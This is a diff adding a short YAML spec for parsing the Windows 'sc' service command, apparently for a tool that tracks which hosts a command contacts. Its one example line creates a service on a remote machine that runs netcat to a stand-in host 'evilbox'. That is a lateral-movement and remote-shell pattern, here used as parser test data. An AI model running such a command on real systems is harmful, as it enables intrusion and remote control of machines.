@@ -1,0 +1,12 @@
+names: [sc]
+# `sc \\server <command> <service>`; `binPath=` is the command the service runs
+by: flags
+options:
+  "binpath=": {kind: line, where: target, shell: cmd}
+operands:
+  - {kind: host, forms: [unc], matches: {re: "(\\\\\\\\|//).*"}}
+  - {kind: text, repeat: true}
+examples:
+  - line: "sc '\\\\ws01' create svc binPath= 'nc evilbox 80'"
+    contacts: [ws01, evilbox]
+    runs: [sc]
